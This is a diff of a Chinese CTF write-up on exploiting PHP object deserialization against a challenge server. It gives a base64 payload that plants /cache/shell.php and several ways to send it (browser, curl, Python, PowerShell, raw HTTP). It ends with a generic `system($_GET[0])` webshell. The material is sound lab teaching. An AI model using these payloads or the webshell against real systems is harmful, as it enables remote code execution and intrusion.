@@ -112,34 +112,109 @@ base64 之后（128 字符）：
 Tzo1OiJDYWNoZSI6Mjp7czozOiJrZXkiO3M6NToic2hlbGwiO3M6NToidmFsdWUiO3M6Mzg6Ijw/cGhwIGVjaG8gZmlsZV9nZXRfY29udGVudHMoJy9mbGFnJyk7Ijt9
 ```
 
-## 4. 打过去
+## 4. 取 flag 的方式（curl 不是必须的）
 
-```bash
-BASE=http://<题目地址>
-PAYLOAD='Tzo1OiJDYWNoZSI6Mjp7czozOiJrZXkiO3M6NToic2hlbGwiO3M6NToidmFsdWUiO3M6Mzg6Ijw/cGhwIGVjaG8gZmlsZV9nZXRfY29udGVudHMoJy9mbGFnJyk7Ijt9'
+两跳永远是同一个逻辑：**先让 `?data=` 反序列化一次**，再 **访问 `/cache/shell.php`**。
+下面几种客户端任选一种，效果完全一样。
 
-# 1) 触发反序列化；__destruct() 在响应结束时写出 /var/www/html/cache/shell.php
-curl -s "$BASE/?data=$PAYLOAD"
-# -> cache warmed
+先记住这两段：
 
-# 2) 访问落地的 php
-curl -s "$BASE/cache/shell.php"
-# -> flag{xxxxxxxx}
+```
+BASE    = http://<题目地址>
+PAYLOAD = Tzo1OiJDYWNoZSI6Mjp7czozOiJrZXkiO3M6NToic2hlbGwiO3M6NToidmFsdWUiO3M6Mzg6Ijw/cGhwIGVjaG8gZmlsZV9nZXRfY29udGVudHMoJy9mbGFnJyk7Ijt9
 ```
 
-或者用仓库里的脚本（自动算长度、自动两跳）：
+### 4.1 浏览器地址栏（零工具，最省事）
 
-```bash
-python3 exploit/solve.py --url http://<题目地址>
+第一跳直接把整条 URL 贴进地址栏：
+
+```
+http://<题目地址>/?data=Tzo1OiJDYWNoZSI6Mjp7czozOiJrZXkiO3M6NToic2hlbGwiO3M6NToidmFsdWUiO3M6Mzg6Ijw/cGhwIGVjaG8gZmlsZV9nZXRfY29udGVudHMoJy9mbGFnJyk7Ijt9
 ```
 
-想换成命令执行版也行，把 `value` 换成：
+页面显示 `cache warmed` 之后，地址栏改成：
+
+```
+http://<题目地址>/cache/shell.php
+```
+
+flag 就出现在页面上。
+
+> 这段 payload 里只有 `/`，浏览器不会改写它，所以能直接贴。如果自己生成的 base64
+> 里出现 `+`，它在查询串里会被当成空格——把它换成 `%2B`，或者先做一次 urlencode。
+
+### 4.2 页面上的输入框
+
+首页那个 `base64(serialize($cache))` 输入框就是干这个的：把 PAYLOAD 粘进去点
+`warm`，浏览器会自动做百分号编码。然后同样访问 `/cache/shell.php`。
+
+### 4.3 curl（保留）
+
+```bash
+curl -s "$BASE/?data=$PAYLOAD"        # -> cache warmed
+curl -s "$BASE/cache/shell.php"       # -> flag{...}
+```
+
+更稳妥的写法是让 curl 自己编码，避免 `+` `/` `=` 被误解：
+
+```bash
+curl -s -G --data-urlencode "data=$PAYLOAD" "$BASE/"
+# 等价：curl --get --data-urlencode ...
+```
+
+### 4.4 Python（标准库，无第三方依赖）
+
+```bash
+python3 exploit/solve.py --url "$BASE"
+# 或一行：
+python3 -c "import base64,urllib.request as u;p='Tzo1OiJDYWNoZSI6Mjp7czozOiJrZXkiO3M6NToic2hlbGwiO3M6NToidmFsdWUiO3M6Mzg6Ijw/cGhwIGVjaG8gZmlsZV9nZXRfY29udGVudHMoJy9mbGFnJyk7Ijt9';print(u.urlopen('$BASE/?data='+p).read().decode()[-20:]);print(u.urlopen('$BASE/cache/shell.php').read().decode())"
+```
+
+### 4.5 PowerShell（Windows 自带，不需要 curl）
+
+```powershell
+powershell -ExecutionPolicy Bypass -File exploit\solve.ps1 -Url "$BASE"
+# 会打印 payload、base64、cache warmed，最后输出：
+# [+] flag: flag{...}
+```
+
+脚本里用的是 `Invoke-WebRequest` + `[Uri]::EscapeDataString()`，不依赖 WSL/Git Bash/curl。
+
+### 4.6 任意 HTTP 客户端 / Burp Repeater
+
+Raw 请求两条即可：
+
+```http
+GET /?data=Tzo1OiJDYWNoZSI6Mjp7czozOiJrZXkiO3M6NToic2hlbGwiO3M6NToidmFsdWUiO3M6Mzg6Ijw/cGhwIGVjaG8gZmlsZV9nZXRfY29udGVudHMoJy9mbGFnJyk7Ijt9 HTTP/1.1
+Host: <题目地址>
+Connection: close
+
+```
+
+```http
+GET /cache/shell.php HTTP/1.1
+Host: <题目地址>
+Connection: close
+
+```
+
+Postman / Yaak / HTTPie 同理：
+
+```bash
+http GET "$BASE/?data=$PAYLOAD"          # HTTPie
+http GET "$BASE/cache/shell.php"
+```
+
+### 4.7 想打命令执行版
+
+把 `value` 换成：
 
 ```php
 <?php system('cat /flag');
 ```
 
 对应长度 26，序列化后同样丢进 `?data=`，然后访问 `/cache/shell.php`。
+写成 `<?php system($_GET[0]);` 就变成一个标准的 GET 马，`/cache/shell.php?0=id`。
 
 ## 5. flag 从哪来
 
